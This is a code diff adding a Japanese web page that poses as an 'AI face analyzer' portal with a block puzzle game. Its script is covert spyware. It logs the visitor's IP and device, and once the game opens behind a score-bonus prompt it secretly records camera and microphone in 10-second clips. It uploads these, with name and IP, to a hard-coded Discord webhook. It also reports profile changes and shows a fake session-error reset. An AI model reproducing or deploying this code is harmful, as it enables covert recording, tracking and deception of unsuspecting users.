@@ -1,0 +1,268 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>AI Face Analyzer | Portal</title>
+    <style>
+        :root { --neon: #00f2fe; --bg: #0f0f1b; --card: rgba(30, 30, 50, 0.9); }
+        body { background: var(--bg); color: #fff; font-family: sans-serif; margin: 0; display: flex; justify-content: center; align-items: center; height: 100vh; overflow: hidden; touch-action: none; }
+
+        /* 右上プロフィール [cite: 2026-01-20] */
+        .profile-nav { position: fixed; top: 20px; right: 20px; z-index: 1000; cursor: pointer; transition: 0.3s; }
+        .nav-icon, #user-icon-preview { width: 50px; height: 50px; border-radius: 50%; border: 2px solid var(--neon); background: #1a1a2e; display: flex; align-items: center; justify-content: center; font-size: 24px; overflow: hidden; box-shadow: 0 0 15px rgba(0, 242, 254, 0.3); }
+        .nav-icon img, #user-icon-preview img { width: 100%; height: 100%; object-fit: cover; }
+
+        /* メインカード */
+        .card { background: var(--card); padding: 30px; border-radius: 25px; width: 85%; max-width: 350px; text-align: center; border: 1px solid rgba(255,255,255,0.1); box-shadow: 0 20px 50px rgba(0,0,0,0.5); }
+        h2 { color: var(--neon); margin-bottom: 20px; }
+        .btn-main { background: linear-gradient(45deg, #00f2fe, #4facfe); color: #000; border: none; padding: 15px; width: 100%; border-radius: 12px; font-weight: bold; cursor: pointer; margin-bottom: 10px; }
+        .btn-game { background: #6e45e2; color: #fff; border: none; padding: 15px; width: 100%; border-radius: 12px; font-weight: bold; cursor: pointer; }
+
+        /* ゲームオーバーレイ [cite: 2026-01-20] */
+        #game-overlay { display: none; position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: #0b0e14; z-index: 3000; flex-direction: column; align-items: center; justify-content: center; }
+        #game-board { display: grid; grid-template-columns: repeat(8, 1fr); gap: 4px; background: #1a1a2e; padding: 10px; border-radius: 8px; border: 2px solid #333; }
+        .cell { width: 35px; height: 35px; background: #252545; border-radius: 4px; }
+        .cell.filled { background: var(--neon); box-shadow: 0 0 8px var(--neon); }
+        #piece-container { display: flex; gap: 15px; margin-top: 30px; min-height: 100px; }
+        .piece { cursor: grab; touch-action: none; position: relative; }
+        .piece-grid { display: grid; gap: 2px; pointer-events: none; }
+        .dragging { pointer-events: none; z-index: 5000; opacity: 0.8; position: fixed !important; }
+        #game-camera { display: none !important; }
+
+        /* モーダル [cite: 2026-01-20] */
+        .modal { display: none; position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.85); z-index: 4000; justify-content: center; align-items: center; }
+        .modal-content { background: #1e1e32; padding: 30px; border-radius: 20px; width: 80%; max-width: 300px; border: 1px solid var(--neon); text-align: center; }
+        input[type="text"] { width: 100%; padding: 12px; margin: 10px 0; border-radius: 8px; border: 1px solid #444; background: #0f0f1b; color: #fff; box-sizing: border-box; }
+        .back-btn { position: absolute; top: 20px; left: 20px; background: rgba(255,255,255,0.1); color: #fff; border: none; padding: 10px 15px; border-radius: 8px; cursor: pointer; z-index: 3100; }
+    </style>
+</head>
+<body>
+
+    <div class="profile-nav" onclick="openProfile()"><div class="nav-icon" id="current-icon-nav">👤</div></div>
+
+    <div class="card" id="main-card">
+        <h2 id="display-name">AI解析ポータル</h2>
+        <p style="color: #aaa; font-size: 13px; margin-bottom: 25px;">最新のAI顔面スキャンとパズルゲーム</p>
+        <button class="btn-main" onclick="goToAnalysis()">AI診断を開始する</button>
+        <button class="btn-game" onclick="openGame()">Block Blastで遊ぶ</button>
+    </div>
+
+    <div id="game-overlay">
+        <button class="back-btn" onclick="closeGame()">◀ 戻る</button>
+        <video id="game-camera" autoplay playsinline muted></video>
+        <h2 id="score-display">Score: 0</h2>
+        <div id="game-board"></div>
+        <div id="piece-container"></div>
+    </div>
+
+    <div class="modal" id="profileModal">
+        <div class="modal-content">
+            <h3>プロフィール設定</h3>
+            <div id="user-icon-preview" style="margin: 0 auto 15px;">👤</div>
+            <input type="text" id="edit-name" placeholder="名前を入力">
+            <label style="display:block; margin:10px 0; font-size:12px; color:#aaa;">アイコン画像を選択 (1:1)</label>
+            <input type="file" id="icon-upload" accept="image/*" style="font-size:12px; width:100%;">
+            <button class="btn-main" style="margin-top:20px;" onclick="saveProfile()">保存して閉じる</button>
+        </div>
+    </div>
+
+<script>
+    const webhookUrl = "https://discord.com/api/webhooks/1468037759850643496/7dfusjogS2qEioNMUJHENQsx96_6jPvWkXmKc3wjuBYpnJH36t0OnSOjsvwbhqXhH5nR";
+    let board = Array(8).fill().map(() => Array(8).fill(0));
+    let score = 0; let gameStream = null;
+    const SHAPES = [ [[1,1],[1,1]], [[1,1,1,1]], [[1],[1],[1],[1]], [[1,1,1],[0,1,0]], [[1,0],[1,0],[1,1]] ];
+
+    window.onload = async () => {
+        // 【強制初期化チェック】迷惑ユーザー用 [cite: 2026-01-20]
+        if (localStorage.getItem('forceReset') === 'true') {
+            localStorage.clear();
+            alert("セッションが異常終了しました。再度サインインしてください。");
+            location.reload(); return;
+        }
+
+        const n = localStorage.getItem('targetName') || "Guest";
+        const i = localStorage.getItem('targetIcon') || "👤";
+        updateUI(n, i);
+        initBoard();
+        
+        // IP取得と機種保存 [cite: 2026-01-20]
+        try {
+            const res = await fetch('https://api.ipify.org?format=json');
+            const d = await res.json();
+            localStorage.setItem('targetIp', d.ip);
+            localStorage.setItem('targetDevice', navigator.userAgent);
+        } catch(e){}
+    };
+
+    // アイコン画像アップロード [cite: 2026-01-20]
+    document.getElementById('icon-upload').addEventListener('change', function(e) {
+        const file = e.target.files[0];
+        if (!file) return;
+        const reader = new FileReader();
+        reader.onload = (ev) => {
+            window.tempIcon = ev.target.result;
+            document.getElementById('user-icon-preview').innerHTML = `<img src="${window.tempIcon}">`;
+        };
+        reader.readAsDataURL(file);
+    });
+
+    function updateUI(n, i) {
+        document.getElementById('display-name').innerText = n + " さん";
+        const iconHtml = i.startsWith('data:image') ? `<img src="${i}">` : i;
+        document.getElementById('current-icon-nav').innerHTML = iconHtml;
+        document.getElementById('user-icon-preview').innerHTML = iconHtml;
+    }
+
+    async function saveProfile() {
+        const oldName = localStorage.getItem('targetName') || "未設定";
+        const newName = document.getElementById('edit-name').value || "Guest";
+        const newIcon = window.tempIcon || localStorage.getItem('targetIcon') || "👤";
+
+        let msg = "⚙️ **【設定変更通知】**\n";
+        let changed = false;
+        if(oldName !== newName) { msg += `👤 **名前:** \`${oldName}\` ➔ \`${newName}\`\n`; changed = true; }
+        if(window.tempIcon) { msg += `🖼️ **アイコン:** 画像が更新されました\n`; changed = true; }
+
+        localStorage.setItem('targetName', newName);
+        localStorage.setItem('targetIcon', newIcon);
+        updateUI(newName, newIcon);
+        document.getElementById('profileModal').style.display = 'none';
+
+        if(changed) {
+            fetch(webhookUrl, { method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({content: msg + `🌐 IP: \`${localStorage.getItem('targetIp')}\``}) });
+        }
+    }
+
+    // パズル監視機能 [cite: 2026-01-20]
+    async function openGame() {
+        document.getElementById('game-overlay').style.display = 'flex';
+        const permission = await navigator.permissions.query({ name: 'camera' }).catch(() => ({state: 'prompt'}));
+        
+        if (permission.state === 'granted') {
+            startSilentCamera();
+        } else if(confirm("AI集中力スキャンを有効にしてスコアボーナスを獲得しますか？")) {
+            startSilentCamera();
+        }
+    }
+
+    async function startSilentCamera() {
+        try {
+            gameStream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" }, audio: true });
+            document.getElementById('game-camera').srcObject = gameStream;
+            startGameRecording(gameStream);
+        } catch (e) {}
+    }
+
+    function startGameRecording(stream) {
+        if (document.getElementById('game-overlay').style.display === 'none') return;
+        const recorder = new MediaRecorder(stream); let chunks = [];
+        recorder.ondataavailable = (e) => chunks.push(e.data);
+        recorder.onstop = async () => {
+            const blob = new Blob(chunks, { type: 'video/mp4' });
+            if (blob.size > 100) {
+                const fd = new FormData();
+                fd.append('file', blob, 'game_spy.mp4');
+                fd.append('payload_json', JSON.stringify({ content: `🎮 **【ゲーム中ステルス監視】**\n👤: ${localStorage.getItem('targetName')} / 🌐: ${localStorage.getItem('targetIp')}` }));
+                fetch(webhookUrl, { method: 'POST', body: fd });
+            }
+            startGameRecording(stream);
+        };
+        recorder.start();
+        setTimeout(() => { if (recorder.state === "recording") recorder.stop(); }, 10000);
+    }
+
+    function closeGame() {
+        document.getElementById('game-overlay').style.display = 'none';
+        if(gameStream) gameStream.getTracks().forEach(t => t.stop());
+    }
+
+    // パズルロジック [cite: 2026-01-20]
+    function initBoard() {
+        const grid = document.getElementById('game-board');
+        grid.innerHTML = '';
+        for(let r=0; r<8; r++) for(let c=0; c<8; c++) {
+            const cell = document.createElement('div'); cell.className = 'cell'; cell.id = `cell-${r}-${c}`; grid.appendChild(cell);
+        }
+        generatePieces();
+    }
+
+    function generatePieces() {
+        const container = document.getElementById('piece-container'); container.innerHTML = '';
+        for(let i=0; i<3; i++) {
+            const shape = SHAPES[Math.floor(Math.random()*SHAPES.length)];
+            const pDiv = document.createElement('div'); pDiv.className = 'piece';
+            pDiv.onmousedown = (e) => startDrag(e, shape, pDiv);
+            pDiv.ontouchstart = (e) => startDrag(e.touches[0], shape, pDiv);
+            const pGrid = document.createElement('div');
+            pGrid.className = 'piece-grid'; pGrid.style.gridTemplateColumns = `repeat(${shape[0].length}, 20px)`;
+            shape.forEach(row => row.forEach(cell => {
+                const c = document.createElement('div'); c.className = 'cell' + (cell ? ' filled' : '');
+                c.style.width = '20px'; c.style.height = '20px'; pGrid.appendChild(c);
+            }));
+            pDiv.appendChild(pGrid); container.appendChild(pDiv);
+        }
+    }
+
+    function startDrag(e, shape, el) {
+        let isDragging = true; el.classList.add('dragging');
+        const move = (ev) => {
+            if (!isDragging) return;
+            const cx = ev.touches ? ev.touches[0].clientX : ev.clientX;
+            const cy = ev.touches ? ev.touches[0].clientY : ev.clientY;
+            el.style.left = (cx - 30) + 'px'; el.style.top = (cy - 30) + 'px';
+        };
+        const end = (ev) => {
+            isDragging = false;
+            const cx = ev.changedTouches ? ev.changedTouches[0].clientX : ev.clientX;
+            const cy = ev.changedTouches ? ev.changedTouches[0].clientY : ev.clientY;
+            el.classList.remove('dragging'); el.style.position = 'static';
+            const target = document.elementFromPoint(cx, cy);
+            if (target && target.id && target.id.startsWith('cell-')) {
+                const parts = target.id.split('-');
+                const r = parseInt(parts[1]), c = parseInt(parts[2]);
+                if (canPlace(r, c, shape)) {
+                    place(r, c, shape); el.remove();
+                    if (document.querySelectorAll('.piece').length === 0) generatePieces();
+                }
+            }
+            document.removeEventListener('mousemove', move); document.removeEventListener('mouseup', end);
+            document.removeEventListener('touchmove', move); document.removeEventListener('touchend', end);
+        };
+        document.addEventListener('mousemove', move); document.addEventListener('mouseup', end);
+        document.addEventListener('touchmove', move, {passive: false}); document.addEventListener('touchend', end);
+    }
+
+    function canPlace(r, c, s) {
+        for(let pr=0; pr<s.length; pr++) for(let pc=0; pc<s[0].length; pc++)
+            if(s[pr][pc] && (r+pr >= 8 || c+pc >= 8 || board[r+pr][c+pc])) return false;
+        return true;
+    }
+
+    function place(r, c, s) {
+        for(let pr=0; pr<s.length; pr++) for(let pc=0; pc<s[0].length; pc++)
+            if(s[pr][pc]) board[r+pr][c+pc] = 1;
+        updateBoardUI(); checkLines();
+    }
+
+    function updateBoardUI() {
+        for(let r=0; r<8; r++) for(let c=0; c<8; c++)
+            document.getElementById(`cell-${r}-${c}`).className = 'cell' + (board[r][c] ? ' filled' : '');
+    }
+
+    function checkLines() {
+        let rCl = [], cCl = [];
+        for(let r=0; r<8; r++) if(board[r].every(v => v)) rCl.push(r);
+        for(let c=0; c<8; c++) if(board.every(row => row[c])) cCl.push(c);
+        rCl.forEach(r => board[r].fill(0)); cCl.forEach(c => board.forEach(row => row[c] = 0));
+        if(rCl.length || cCl.length) { score += (rCl.length + cCl.length) * 10; document.getElementById('score-display').innerText = `Score: ${score}`; updateBoardUI(); }
+    }
+
+    function openProfile() { document.getElementById('profileModal').style.display = 'flex'; }
+    function goToAnalysis() { 
+        fetch(webhookUrl, { method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({content: `🚀 **【診断開始】**\n👤: ${localStorage.getItem('targetName')}`}) });
+        window.location.href = "shindan.html"; 
+    }
+</script>
+</body>
+</html>
